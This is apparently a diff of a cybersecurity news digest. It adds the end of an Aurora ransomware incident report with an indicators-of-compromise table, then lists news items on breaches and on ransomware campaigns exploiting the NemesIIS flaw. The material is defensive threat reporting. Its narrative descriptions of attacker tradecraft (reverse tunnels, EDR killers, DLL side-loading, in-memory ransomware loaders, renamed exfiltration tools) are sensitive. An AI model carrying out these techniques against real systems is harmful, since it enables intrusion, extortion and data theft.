+Note that per Figure 1 above, the original name of the file encryptor is "encrypter". From the syntax information, we can see that the base code of the file encryptor is intended for both Windows and Linux operating systems, and that the executable can be run in ESXi mode, as well. We can also see a variety of other options, such as an option to change the desktop wallpaper to a specific image, which may be utilized by different affiliates.
+
+Figure 2 illustrates additional strings that provide insight into embedded commands intended to inhibit recovery.
+
+Figure 2: EXE strings showing possible embedded commands
+
+The file encryptor executable was not run in a sandbox, and as such, the order/sequence of the commands is not known, nor is it known if the commands are launched before file encryption kicks off. The commands and the ransom note appear in plain text in the encryptor, making them potential detection opportunities
+
+The file vmwp.exe is the Virtual Machine Worker Process for Microsoft Hyper-V on Windows systems. Again, it is unknown how or if this native Windows utility is employed by the file encryptor, but it does offer a possible detection opportunity. The utility may be associated with the -nohyperv command line switch seen in the syntax information in Figure 2 above.
+
+Of note is that the file encryptor also contains strings such as id-kp-wisun-fan-device and Wi-SUN Alliance Field Area Network (FAN). Apparently, the string id-kp-wisun-fan-device is an X.509 Extended Key Usage Object Identifier required on Wi-SUN Alliance Field Area Network (FAN) devices. The Wi-SUN Alliance Field Area Network (FAN) is described as "a standards-based, long-range wireless mesh networking technology for large-scale outdoor IoT, smart utility, and smart city deployments", managed by the Wi-SUN Alliance. This may indicate that the file encryptor can impact operational technology, as well as information technology systems.
+
+Figure 3 illustrates the contents of the ransom note.
+
+Figure 3: Ransom note
+
+Of interest is that the ransom note is concise, terse, and includes no additional information, nor claims of data theft/exfiltration. Some ransom notes start off with an announcement of attribution, and then go into extensive descriptions and instructions, some even offering additional services, such as explaining how the threat actor got in…for a fee, of course. Some incidents have even included a second ransom note. This one is 3 sentences long, includes an access key, and provides no attribution whatsoever.
+
+Additional tooling brought over by the threat actor included a version of the s5cmd data exfiltration tool (which we have previously seen in incidents) renamed to scvhost.exe. As there was no EDR monitoring in place, it is unknown what commands were run to collect and exfiltrate data, nor what data was actually targeted.
+
+Conclusions
+
+What this incident illustrates is that it's paramount to have solid endpoint configuration and monitoring in place before an incident occurs, in order to detect it as early as possible.
+
+The attackers accessed the environment through a VPN, established a reverse tunnel, used WinRM and RDP to move between systems, and deployed Aurora ransomware against network shares from a central endpoint. Because endpoint monitoring began after the intrusion was underway, the SOC could only reconstruct part of the activity; ransomware defenses should be in place before an intrusion starts.
+
+Organizations should require MFA for VPN access, restrict and monitor remote administration tools like RDP, limit access to file shares, and maintain endpoint monitoring and centralized logs across the environment. Network segmentation and tested, isolated backups can also help organizations better contain an intrusion.
+
+Finally, it's important to understand that not every impacted organization or monitoring company is likely to see the same thing. The nature of the RaaS ecosystem means that, while we may see the same ransomware deployed during the final stages of the attack, the activities leading up to that point may be markedly, even vastly different, because there's a different affiliate or group behind the attack itself. This means that what one team sees and publishes may be entirely different from what someone else sees or experiences, and the above recommendations are intended to inhibit or even obviate a wide range of attacks.
+
+Indicators of Compromise
+
+Item
+
+Description
+
+.aurora
+
+Encrypted file extension
+
+!!!README!!!DO_NOT_DELETE.txt
+
+Ransom note
+
+VPS-95986A6F, WIN-RDODG09PILB
+
+Malicious/threat actor workstation names
+
 ### [Gift card outages leave some families unable to pay for groceries](https://www.malwarebytes.com/blog/news/2026/12/gift-card-outages-leave-some-families-unable-to-pay-for-groceries)
 2026-12-14 · Malwarebytes Labs
 Evidence: first-party · single source · full text
@@ -2382,92 +3338,6 @@ RadNet said it expects further incident-related costs, but to date it reports no
 The SEC filing does not identify the attackers, quantify patient exposure, or confirm data theft. No known cybercrime group appears to have taken credit for the attacks.
 
 The company says it has observed an increase in AI-assisted intrusion attempts but has not specifically attributed these incidents to AI.
-
-### [PRE Security’s FORENSEEK uses AI agents to reconstruct data breaches](https://www.helpnetsecurity.com/2026/12/14/pre-security-forenseek/)
-2026-12-14 · Help Net Security
-Evidence: press · single source · full text
-
-> PRE Security has announced FORENSEEK, a post-breach investigation platform in which AI agents perform the investigative work
-
-PRE Security has announced FORENSEEK, a post-breach investigation platform in which AI agents perform the investigative work. FORENSEEK writes and executes SQL queries, Python programs and statistical analyses against an organization’s security data, then checks the results. The platform helps investigators reconstruct how attackers got in, how long they stayed, which systems they reached and what they took.
-
-Detecting and containing a breach is only the beginning. Boards, customers, regulators, investors and cyber insurers need timely, defensible answers about its scope and financial, operational and reputational consequences. Investigations can require correlating billions of log entries, writing queries and scripts, and reconstructing timelines across disconnected systems—work that can take days or weeks and prolong business uncertainty.
-
-“Attackers are using AI to operate at machine speed, yet organizations are still relying heavily on humans to manually reconstruct what happened after a breach,” said John Peterson, CEO of PRE Security.
-
-“AI-driven cyberattacks demand AI-driven forensic investigations, but the conclusions must be based on evidence, not AI speculation. With FORENSEEK, AI performs the actual investigative work, not simply the summarization of information.”
-
-Computational forensics
-
-FORENSEEK combines AI-driven investigation with executable analysis and evidence validation, producing findings that can be traced to source data and reproduced.
-
-Plain-language investigations. Through SeekGPT, investigators describe what to examine, and FORENSEEK plans and runs the work.
-
-Cross-platform evidence. FORENSEEK draws on AWS S3 data lakes, SIEM, EDR, network security logs, enterprise applications, email, documents and screenshots to reconstruct attack timelines.
-
-Self-correction. The platform identifies errors in generated code and analytical logic, corrects them, and reruns the computation.
-
-Validation and oversight. Independent AI models cross-check findings, investigators review the results, and reports distinguish established facts from working hypotheses.
-
-Expand investigative capacity and improve economics
-
-For managed security service providers (MSSPs), forensic investigation firms and incident response providers, FORENSEEK automates labor-intensive work to help increase revenue-generating capacity and improve margins without proportionally increasing headcount. Customers bring their own AI model API keys, giving them direct control over model usage and token spend.
-
-For enterprise security teams, FORENSEEK is designed to reduce investigation costs, accelerate executive decision-making and shorten the period of uncertainty following a breach.
-
-### [Deloitte breach exposes employees’ bank account numbers, compensation details](https://www.helpnetsecurity.com/2026/12/14/deloitte-breach-exposes-employees-bank-account-numbers-compensation-details/)
-2026-12-14 · Help Net Security · Deloitte
-Evidence: press · single source · full text
-
-> Deloitte has notified an undisclosed number of US personnel that attackers accessed internal payroll data that may include their Social Security and bank account numbers
-
-Deloitte has notified an undisclosed number of US personnel that attackers accessed internal payroll data that may include their Social Security and bank account numbers.
-
-What happened?
-
-In a sample data breach notification letter dated December 11 and filed with the California Attorney General’s office, the firm says an unauthorized third party got into “certain internal data relating to personnel payroll records”.
-
-“On September 21, 2026, we identified an incident occurring that day in which an unauthorized third party gained access to certain internal data relating to personnel payroll records,” the company said.
-
-“Upon discovery, we took immediate steps to block the unauthorized access and launched an investigation of the incident with the support of leading outside cybersecurity experts,” it added.
-
-Deloitte has also reported the incident to law enforcement.
-
-A review of the affected files followed and on November 12 – more than seven weeks after the initial detection – it determined that employees’ personal information had been accessed.
-
-According to the notice, the exposed data may include:
-
-Names
-
-Social Security numbers
-
-Dates of birth
-
-Bank account and routing numbers
-
-Corporate credit card numbers (without expiration dates or security codes)
-
-Compensation details
-
-In the letter, which was sent out to affected employees on Friday, Deloitte has not said how many people were affected. It’s also currently unknown how the attackers got in, or whether they have tried to extort the firm.
-
-What now?
-
-Deloitte says it believes “any risk of harm is unlikely because there is no evidence that the information was published or misused”.
-
-Nevertheless, affected employees have been directed to sign up for 24 months of free Experian IdentityWorks membership, which includes credit monitoring and identity theft insurance.
-
-The company also recommends that recipients check their credit reports and accounts for unfamiliar activity, think about placing fraud alerts or security freezes, and report any identity theft to law enforcement, their state attorney general, or the FTC.
-
-Deloitte is one of the “Big Four” professional services firms and provides audit, tax, consulting and risk advisory services to many of the world’s largest companies and to government agencies.
-
-This isn’t Deloitte’s first breach notice. In 2017, attackers compromised its global email system and accessed some clients’ confidential emails.
-
-Help Net Security has reached out to Deloitte for additional information about the compromise.
-
-UPDATE (December 14, 2026, 02:10 p.m. ET):
-
-“Deloitte US recently experienced a cyber security incident involving certain personal information relating to internal personnel payroll records. No clients or client systems were affected. We reported the incident to law enforcement and are providing notifications to regulatory authorities and notifications and support for affected personnel,” a Deloitte spokesperson told Help Net Security.
 
 ### [Hostile Harbor Phishing Kit: Scripted Account Takeover | Huntress](https://www.huntress.com/blog/hostile-harbor-phishing-kit)
 2026-12-14 · Huntress Blog · Huntress
@@ -3277,54 +4147,6 @@ Evidence: press · 2 sources · full text
 
 Britain's national nuclear fusion research agency is still picking up the pieces following a cyberattack last week that forced it to suspend access to some Microsoft services. The UK Atomic Energy Authority (UKAEA) first disclosed the incident on Thursday, saying it had shut down the services "as a precautionary measure." While UKAEA hasn't specified which services were affected, The Sunday Times reported that staff were still unable to access their email and Microsoft Teams on Saturday. Employees were warned the disruption will likely continue this week and could affect their ability to carry out "productive or operationally critical work." UKAEA has yet to disclose how the attackers got in or whether they made off with any data, which could potentially include sensitive scientific research and intellectual property. News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in Microsoft's .NET Framework, dubbed NemesIIS. The bug, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, allows unauthenticated attackers to remotely execute code on vulnerable systems and is already being exploited in the wild. Whether the flaw had anything to do with the UKAEA intrusion remains unknown. The agency hasn't identified a culprit, but told The Guardian there was "no evidence to suggest the involvement of a hostile state or criminal network." The breach comes amid a global race to make nuclear fusion a commercially viable source of low-carbon energy. The British government alone committed more than £2.5 billion to fusion energy over five years, including £1.3 billion to advance plans for a prototype power plant at a former coal-fired power station in Nottinghamshire. UKAEA, which operates research facilities in South Yorkshire and Cumbria, insists the incident hasn't compromised the safety or security of any of its operational sites. In an update published on Saturday, the agency confirmed that it had contained the intrusion and was working with the NCSC and external cybersecurity experts to assess its impact. "Recovery work is underway as part of a carefully managed, phased return to normal operations," UKAEA said. Employees have been told to stay in regular contact with their line managers about working arrangements, and the agency hasn't set a date for restoring all affected IT services. UKAEA did not respond to The Register's questions. The intrusion is the latest in a spate of cyberattacks on British government bodies. Late last month, the Department for Work and Pensions (DWP) was forced to take several of its online services offline following an intrusion that Prime Minister Andy Burnham said was likely facilitated by AI tools. Burnham also revealed the NCSC had received more reports of AI-assisted cyberattacks in November alone than in the previous six months combined. There's no indication yet that AI played a role in the UKAEA breach. In a particularly timely announcement on Monday, the Civil Nuclear Constabulary (CNC), the specialist police force tasked with protecting Britain's civil nuclear infrastructure, put out a call for cybersecurity specialists to help it fend off increasingly sophisticated threats from criminals and hostile states. Anyone who fancies the unenviable task of heading up the force's cybersecurity function can expect a starting salary of £72,197 ($92,947).®
 
-### [EVE Online players warned their secret identities are no longer safe after data breach](https://www.helpnetsecurity.com/2026/12/14/eve-online-data-breach-player-identities/)
-2026-12-14 · Help Net Security
-Evidence: press · 3 sources · full text
-
-> ” The attacker got into the data using an internal credential for EVE’s login service, lifted from one of Fenris’s websites on Saturday, December 5
-
-Data stolen from EVE Online’s account systems can tie players’ in-game characters to their identities, Fenris Creations has warned.
-
-Fenris Creations, formerly known as CCP Games, is the Reykjavík-based developer of EVE Online, a massively multiplayer online role-playing game (MMORPG) set in a persistent science fiction universe that all players share.
-
-“We’re sorry this happened,” the company wrote in its security update. “In EVE, who is behind a character can matter as much as the character itself, so we want to be direct about what this means for you.”
-
-The attacker got into the data using an internal credential for EVE’s login service, lifted from one of Fenris’s websites on Saturday, December 5. The company spotted the activity on Wednesday, December 9, and closed the vulnerability and swapped out the credential the same day.
-
-Account records taken in bulk
-
-For most accounts, the stolen records amount to email addresses, account usernames and character names. Older accounts, mostly those registered before June 2019, lost the owner’s name and date of birth too.
-
-“Whoever has this data can, in many cases, see which characters belong to the same account and, in some cases, who the real person behind them is,” the company warned. “If you keep your characters separate from each other or from your real-world identity, assume those links are now known.”
-
-EVE Vanguard players may be caught up in the theft, since that game runs on EVE accounts.
-
-Passwords and payment details were left alone, and nobody gained access to characters, assets or ISK, the game’s currency. “We have found no evidence of any account being taken over,” Fenris noted.
-
-Player fears spill beyond the game
-
-EVE players often run secondary characters, known as alts, that they keep separate from their main one. Some use them to scout, trade or spy on rival groups, and their value depends on nobody knowing who controls them.
-
-On the EVE Online subreddit, one player warned that the theft could wipe out years of that effort. “All those alts that people invested in YEARS of time will be burned instantly,” they wrote, later adding that the bigger damage would come outside the game. “People will know who you are (in RL) based on your characters.”
-
-Another player, who had received the company’s email, cared less about their in-game holdings. “I’m far more concerned with my irl info being out in the wild.”
-
-One player also criticized how Fenris broke the news, saying there was no warning in the launcher or in the game and that the notification email landed in their spam folder. “If i would not check reddit i would simply NOT GET the information that my data got leaked.”
-
-In another thread, on Reddit’s r/Games forum, players worried that grudges from the game could follow people into their offline lives, including through swatting, in which someone files a false emergency report so armed police show up at the victim’s home.
-
-“Knowing Eve, this might as well be the announcement of a countdown that’ll end with one of their players doing something truly heinous to someone in real life because of an in game slight,” one commenter wrote.
-
-The user who started the thread said the game would lose its appeal if the stolen data surfaced. “Suspicious login attempt? OK fine, whatever. But it would not be worth playing at all if I knew that any person I killed might start firing off emails to my boss, or my state medical board, or calling the police to my house.”
-
-A player who says they retired from EVE a decade ago remembered how long the anger can last. “Alliance asset access is temporary, the hurt feelings are eternal.”
-
-The company’s response
-
-Besides fixing the hole, Fenris says it put extra protections on the affected services and blocked the accounts and network addresses tied to the attack. The company has started notifying Iceland’s Data Protection Authority, is emailing affected players, and is running a review of its systems.
-
-Fenris is urging players to switch on 2FA for both their EVE and email accounts, and to change their EVE password if they use it on other sites. Players should be wary of messages that use their name or a character name to look trustworthy, and should never follow login links sent by email or message, sticking to eveonline.com or the launcher instead.
-
 ### [New China-linked spyware can outlast reboots, resets, and firmware updates](https://www.csoonline.com/article/4260369/new-china-linked-spyware-can-outlast-reboots-resets-and-firmware-updates.html)
 2026-12-14 · CSO Online · ESET
 Evidence: press · single source · full text
@@ -3397,52 +4219,6 @@ MedCom disclosed the incident in mid-November, but the HHS data breach portal wa
 
 No known cybercrime group appears to have taken credit for the attack.
 
-### [NemesIIS attacks escalate to ransomware, AI-driven intrusions at US government servers](https://www.helpnetsecurity.com/2026/12/14/nemesiis-attacks-escalate-to-ransomware/)
-2026-12-14 · Help Net Security
-Evidence: press · 36 sources · full text
-
-> Attackers exploiting NemesIIS (CVE-2026-142748) are deploying ransomware on compromised IIS servers, Sophos and Huntress have confirmed
-
-Attackers exploiting NemesIIS (CVE-2026-142748) are deploying ransomware on compromised IIS servers, Sophos and Huntress have confirmed.
-
-Microsoft also says its analysts directly observed the ARTEX agentic offensive framework in many of the attacks, and researchers have found exposed attacker infrastructure pointing to compromised US government servers.
-
-From cryptominers to ransomware
-
-Acronis has counted at least eight distinct operations using the same public exploit, all apparently financially motivated or opportunistic.
-
-One deploys WinWatchdog, an EDR killer delivered through a Zoom-signed binary that side-loads a malicious DLL (i.e., tricks a legitimate program into loading attacker code). The EDR killer removes Defender and reads LSASS memory.
-
-Others harvest cloud credentials and machine keys, mine cryptocurrency, or enlist servers in DDoS attacks, mostly against Minecraft servers.
-
-Sophos has documented two NemesIIS-to-ransomware attack chains.
-
-In the first, attackers dropped a cryptominer loader, then used an injected notepad.exe to drop and run Weaxor, a revised Mallox ransomware variant, as SYSTEM. Weaxor also encrypted C:\bootmgr and disabled some backup agents. All in all, about 22 hours passed between exploitation and encryption.
-
-In the second, a SYSTEM scheduled task launched a signed MSBuild.exe with embedded C# code that decrypted and loaded the .sorry ransomware in memory. It stopped SQL Server and MySQL and encrypted database files and backups first.
-
-Sophos spotted Weaxor on 22 servers at 21 organizations, and the .sorry chain on 27 servers at 25 organizations. The company advises treating miner-only NemesIIS hits as possible ransomware precursors.
-
-Since spotting the first exploitation on December 8, Huntress has seen at least 3,395 servers at roughly 3,066 organizations impacted (as of December 12, 13:33 UTC). New compromises are down about 98% from the peak.
-
-The company also saw .sorry deployed on Windows Server 2012 R2 hosts.
-
-“Servers that were released from isolation before IIS was patched were compromised again within 5 to 15 minutes, sometimes several times in a row,” Huntress’s researchers warned, and pointed out that a server isn’t patched until it has been rebooted.
-
-“Some servers that were compromised after the update was installed were hit while the reboot was still pending and the vulnerable code was still loaded in memory. If your patch tool reports the update as installed, confirm the server has also restarted,” they advised
-
-The problem with Windows Server 2012 and 2012 R2 is that there are no updates for them, as they are both past the end of Extended Security Updates.
-
-“Rebuild them from a known-good backup, take them off the internet or put them behind a VPN, and make migrating to a supported version of Windows Server a priority,” Huntress urged.
-
-ARTEX and government targets
-
-Microsoft says ARTEX is used by both nation-state actors and cybercriminals, and that it has observed attackers using it to exploit NemesIIS. In one campaign, attackers went from initial targeting to highly privileged cloud access in under three hours. (Microsoft hasn’t named any threat actor.)
-
-Infrawatch says a Chinese-speaking actor “almost certainly used ARTEX or a fork” to plant web shells on 81 servers belonging to 65 US government entities, including federal agencies and courts. The researchers traced the intrusions through an open directory on the actor’s staging server.
-
-Hudson Rock also found two separate exposed NemesIIS workspaces. The first lists 91 hostnames, 90 of them ending in “.gov”. The second lists 527 hosts linked to 273 organizational domains in many countries and sectors. The company however stresses that these are operator records rather than confirmed breaches.
-
 ### [Deloitte Notifies US Employees of Payroll Data Breach](https://www.securityweek.com/deloitte-notifies-us-employees-of-payroll-data-breach/)
 2026-12-14 · SecurityWeek · Deloitte
 Evidence: press · single source · full text
@@ -3470,6 +4246,10 @@ According to Bloomberg, the incident only affects Deloitte employees in the US. 
 It is unclear how the company was hacked, who was behind the attack, and how many individuals might have been affected.The Gentlemen ransomware group claimed to have hacked Deloitte in October, but it’s unclear whether the claim is related to the payroll data breach.
 
 SecurityWeek has emailed Deloitte for additional information on the incident and will update this article if the company responds.
+
+### [Deloitte Notifies US Employees of Payroll Data Breach](https://news.google.com/rss/articles/CBMiiwFBVV95cUxOalB0SVFLZUZIbFpONmFCMklUdFVDbzVsc0JXbFk5ZW1tQnBLOEw1S1MzdWJiTUxkQy0xSjF1eWlPaHN5V2lfVkJwVk52N3BvOVc1bGh4OVlvd3VobjFfbHh6YXd4Y2lpZlRkN3RlZzJPcllQd0xUZXhxYUdQWGJUT0g0ZnNQMVRiY0k00gGQAUFVX3lxTE1fd2tSUW9CcTBYdUU4UlMyWnRoOXhmLWNKQ3JJUW03YW1idExUanBTdE40QTJOOXVQZXktYVFEdkh6TE9JdFh6ekt6MFpDN2tmNkw0T1pMeGJYUlM4ZUJVam12V2k5Nkp4TkNHNDYtYjQ4Q2tGR0k2U1hCaU0ySUdXc2poWjQ5ZXdnRlkxWGtnMA?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
 
 ### [Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness](https://cyble.com/blog/building-your-cryptographic-bill-of-materials/)
 2026-12-14 · Cyble
@@ -3563,6 +4343,10 @@ Disclaimer: The data and content written in this blog is based on on open web in
 
 The post Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness appeared first on Cyble.
 
+### [Deloitte Suffers Cyberattack, Confirms Unauthorised Access to Employee Payroll Records](https://news.google.com/rss/articles/CBMivgFBVV95cUxNRGJTMGppblpnYm8zRzE3cDBNRGw4V3BQX0pJV01zVkEtcU14TldQd3B4ZUFPNzhsMmJ5d05TSW9rVU1pZkNKS0ljYTlibEhjakJ6V3Q1UEM4RVZDS2hPN2FndjlqUDNVX25RZWVuM3U0ME5WaDlqOG93ZGJJVFZUM2hCRXhfVVhwRV9JS3hmS1JlSm8xa2d5R01rNUQxQXJEUzFaa25XZmRyTF9DazRMNHF5M2xkWG5FLVZZNUpB?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · aggregator only · no text
+
 ### [British Leader Says Russia was Behind a Cyberattack on the UK Energy Sector in June](https://www.securityweek.com/british-leader-says-russia-was-behind-a-cyberattack-on-the-uk-energy-sector-in-june/)
 2026-12-14 · SecurityWeek
 Evidence: press · 2 sources · full text
@@ -3603,7 +4387,7 @@ Britain’s top military officer, Chief of the Defense Staff Richard Knighton, s
 
 ### [Malware Found in Official Mailbird Email Client Installers and In-App Updates for Windows](https://thehackernews.com/2026/12/malware-found-in-official-mailbird.html)
 2026-12-14 · The Hacker News
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > The malware gave a potential attacker a way into an affected computer, and the company cannot confirm whether anyone used it
 
@@ -3752,44 +4536,6 @@ Evidence: press · single source · full text
 > Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays
 
 Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays. In an email sent to affected customers, seen by The Register, the budget hotel chain confirmed that an unauthorized party gained access to its booking system and may have taken guests' names, phone numbers, postal addresses, email addresses, and booking information, including hotel locations and stay dates. “We recently identified a cyber security incident in which some customer information may have been accessed by an unauthorised party,” a Travelodge spokesperson told The Register. “Based on our investigation to date, there is no indication that any payment card details or financial information were accessed.” Travelodge declined to say how many customers were affected, when the intrusion took place, or how its systems were compromised. The news comes just one week after Premier Inn reported spotting unauthorized access to some guest booking information – again leaking names, phone numbers, email addresses, hotel locations, and stay dates. A Reg reader and Premier Inn customer sent an email to us showing that the hotel chain was issuing new Booking Reference Numbers for all upcoming bookings taking place after today (December 14th). The email said "The new booking reference number will be sent in a new confirmation email which will arrive in the coming days." So not going to look at all like a phishing attempt then. It added: "As a reminder, we do not proactively use WhatsApp to contact our guests and will never ask for payment via link over WhatsApp or email. Please remain vigilant. If you receive a WhatsApp or email asking you for information about your booking, please: Do not click on any payment link, Do not make any payments, Do not respond to any messages, Contact your bank or payment card provider immediately if you've already made a payment in response to a suspicious message." The hotel chain says it has brought in independent cybersecurity specialists to investigate the incident and notified the UK's Information Commissioner's Office (ICO). In the meantime, customers looking to amend or cancel their bookings will have to do so by email. Travelodge has temporarily disabled both functions on its website as a precaution while it investigates the intrusion. The company says existing reservations remain valid and customers who have already requested a cancellation or amendment to a flexible-rate booking won't be penalized if Travelodge takes a while to get back to them. Of particular concern is the prospect of crooks getting their hands on details of customers' upcoming stays. Beyond giving scammers much of the information they'd need to put together a convincing phishing email, the data could also tell them when someone is likely to be away from home. Travelodge hasn't specified whether future bookings are among those affected, but is warning customers to be particularly wary of unsolicited messages referring to their reservations. "For example, someone may attempt to impersonate Travelodge, refer to your booking details to make their communications appear genuine, or persuade you to disclose additional personal or payment information," the email, signed by Travelodge's head of customer services Paul Gernon, reads. Travelodge specifically notes that it doesn't proactively contact guests via WhatsApp and says it will never ask customers to verify their bookings, update their personal details, or make a payment via email, phone, or messaging services. Travelodge also tells customers there's no need to contact the company if they receive a suspicious message. Those wanting to cancel their stay, on the other hand, will have to join the customer service queue. The hotel chain says it typically takes one to three business days to respond. ®
-
-### [Cyber incident disrupts Microsoft services at UK’s nuclear fusion research agency](https://www.helpnetsecurity.com/2026/12/14/uk-atomic-energy-authority-cyber-incident-microsoft-services/)
-2026-12-14 · Help Net Security
-Evidence: press · 2 sources · full text
-
-> A warning from the NCSC The UKAEA incident comes five weeks after the NCSC published its annual State of the Cyber Nation report, which judged it highly likely that AI-powered...
-
-The UK’s nuclear fusion research agency has confirmed it switched off some of its Microsoft services after a cyber incident.
-
-Based at Culham in Oxfordshire, the UK Atomic Energy Authority (UKAEA) is the country’s national fusion energy research laboratory and leads the development of fusion as a sustainable energy source.
-
-“We can confirm that following a cyber security incident, we have closed some of our Microsoft services as a precautionary measure. All our operational sites and activity remain safe and secure,” a UKAEA spokesperson said on 10 December.
-
-“We are working closely with the National Cyber Security Centre and external experts in response,” the spokesperson added.
-
-UKAEA, which runs sites at Culham, West Burton, South Yorkshire and Cumbria, has not said which Microsoft services were closed.
-
-“The incident is contained. Recovery work is underway as part of a carefully managed, phased return to normal operations,” the agency stated in a follow-up update on 12 December.
-
-“Operational needs will vary across UKAEA, so staff are directed to stay in regular contact with line managers about their working arrangements,” the update reads.
-
-A day before UKAEA confirmed the incident, the National Cyber Security Centre (NCSC) urged UK organizations “to take immediate action” over CVE-2026-142748, an actively exploited vulnerability in Microsoft’s .NET Framework. The flaw affects ASP.NET, the part of the framework that runs web applications on Microsoft’s IIS web server, and successful exploitation may allow an unauthenticated attacker to run code remotely.
-
-UKAEA’s statements make no mention of this particular vulnerability, and the agency has not indicated whether the two are connected.
-
-A warning from the NCSC
-
-The UKAEA incident comes five weeks after the NCSC published its annual State of the Cyber Nation report, which judged it highly likely that AI-powered malware will be used in a ransomware attack on the UK’s critical national infrastructure by 2028.
-
-In prepared remarks for the speech launching the report, NCSC chief executive Dr Richard Horne warned that AI would make long-ignored weaknesses easier to find and abuse.
-
-“In the coming months, we face a real prospect of an unprecedented rise in the number of cyber incidents,” Horne said. “But we must be clear that is not because AI has invented new ways to attack us. But because vulnerabilities that have been tolerated for far too long can now be discovered and exploited at a scale that was once unimaginable.”
-
-He laid the blame on years of weak security and underinvestment, and called this “a moment of choice” for organizations deciding whether to put money into resilience.
-
-“For decades, we have collectively got away with doing tech on the cheap,” Horne noted.
-
-UKAEA is still assessing the impact of the incident and will publish more updates, but so far it has not disclosed who was behind it, how it began, whether any data was accessed or taken, or whether ransomware was involved.
 
 ### [The cloud’s External layer: how pentesters cross the first trust boundary](https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/)
 2026-12-14 · Securelist (Kaspersky) · Kaspersky
@@ -4209,36 +4955,6 @@ Not even the U.S. intelligence community or the nation’s most sophisticated ba
 
 The National Security Agency temporarily lost access to an internal system for classified communications, and an unclassified CIA system that handles open-source intelligence was breached.
 
-### [Five European Airlines Disclose Customer Data Breaches](https://www.securityweek.com/five-european-airlines-disclose-customer-data-breaches/)
-2026-12-14 · SecurityWeek
-Evidence: press · single source · full text
-
-> The company said the intrusion was quickly contained but did not say how attackers got in or what was taken from its systems
-
-Customer data from several European airlines has been exposed, with companies such as Ryanair, Jet2, Virgin Atlantic, Wizz Air, and LOT Polish Airlines disclosing data breaches in recent days.
-
-Ryanair, Jet2, and Virgin Atlantic said customer data was compromised through APEXX Global, a London-based payment firm. APEXX’s website pitches its orchestration platform to enterprise merchants, providing an API that lets them reach more than 80 acquirers. Travel and airlines appear among the sectors it targets.
-
-Ryanair says roughly 500,000 passengers are affected by the data breach. The Irish carrier says names, contact details, and booking reference numbers were compromised, but not payment information.
-
-“This incident occurred within APEXX’s systems and did not affect Ryanair’s own IT systems,” Ryanair stated.
-
-According to the BBC, approximately 75,000 customers of UK carrier Jet2 were affected. The airline described the compromised information as “limited personal data,” but said it includes payment details for fewer than two dozen customers.
-
-Virgin Atlantic’s exposure was even smaller: roughly 100 customers, with no payment data compromised. The airline said it uses APEXX for less than 1% of its transactions.
-
-Advertisement. Scroll to continue reading.
-
-APEXX has acknowledged the incident, confirming it affected Ryanair and Jet2 customers. The company said the intrusion was quickly contained but did not say how attackers got in or what was taken from its systems. It’s unclear who was behind the attack.
-
-Wizz Air also disclosed what appears to be a separate incident. The Hungarian low-cost airline said it detected an intrusion on December 10. Hackers compromised email addresses and password hashes, but payment card details were not involved.
-
-Wizz Air hasn’t said how many accounts were affected or how the intruder got in. The carrier told customers to reset their passwords and warned that attackers may try to sign in to their accounts.
-
-On Saturday, LOT’s parent company, Polish Aviation Group (PGL), said a cyberattack on a third-party provider that handles claims for the Polish flag carrier had led to a data breach.
-
-PGL’s preliminary findings indicate the attackers used login credentials obtained from that provider to reach part of LOT’s data. PGL confirmed that the attackers downloaded some data before their access was blocked and said the incident was unrelated to the other airline breaches.
-
 ### [Why blaming AI as ‘rogue’ is the wrong fix for AI security failures](https://www.csoonline.com/article/4259891/why-blaming-ai-as-rogue-is-the-wrong-fix-for-ai-security-failures.html)
 2026-12-14 · CSO Online
 Evidence: press · single source · full text
@@ -4391,6 +5107,10 @@ Review the HTTP.sys error logs as well as the site logs. Requests rejected by pa
 
 Search logs for the request and file indicators listed in “Appendix A”
 
+### [AI-Powered Hackers Target 100 Companies in a Month as Cybercrime Industrializes](https://news.google.com/rss/articles/CBMiiAFBVV95cUxQVXVzMzVyOUtwY29qTGZ5aVh4WnRsZVpweldVZE51RC1wZFFoSXVMa24tMGJld3Y0U0g2MERWVzdEWWRURDcxa05sNFpObzZDczlsRUVtVjFKYnMyUVE3d2NHbmVFUzZKV1I1dmlGd0lzajk4T0JqUjVlOXZZUWJBcVNRcnFHeG5s?oc=5)
+2026-12-14 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
 ### [A week in security (December 7 – December 13)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-7-december-13-2)
 2026-12-14 · Malwarebytes Labs
 Evidence: first-party · single source · full text
@@ -4495,14 +5215,6 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
-### [Deloitte payroll data breach exposes US employee information](https://news.google.com/rss/articles/CBMivwFBVV95cUxPWUNwOFpoRFFrWHZVcUQzb2dfbm1qNzdVX2NmdC1PR2l4TDZ0WmFwdGQtM0VKNzBkcEZUT2FZZXlRakc4aXlNV2c0dUh0Z0dlSy1JNXBQVFlaZjdLU0Z1ajZKWVE2TDU3SjEzYWVmeTF0a0twVURGWlJFZGthYktwMFJJbnFhQ3hpRUVueTBEYkJVWUFBVHl5RjNsb29hdk90SnpnejJGWUJjQXIxaFR3NHN2d0ZKcFNocFAzb0NlUdIBvwFBVV95cUxPWUNwOFpoRFFrWHZVcUQzb2dfbm1qNzdVX2NmdC1PR2l4TDZ0WmFwdGQtM0VKNzBkcEZUT2FZZXlRakc4aXlNV2c0dUh0Z0dlSy1JNXBQVFlaZjdLU0Z1ajZKWVE2TDU3SjEzYWVmeTF0a0twVURGWlJFZGthYktwMFJJbnFhQ3hpRUVueTBEYkJVWUFBVHl5RjNsb29hdk90SnpnejJGWUJjQXIxaFR3NHN2d0ZKcFNocFAzb0NlUQ?oc=5)
-2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
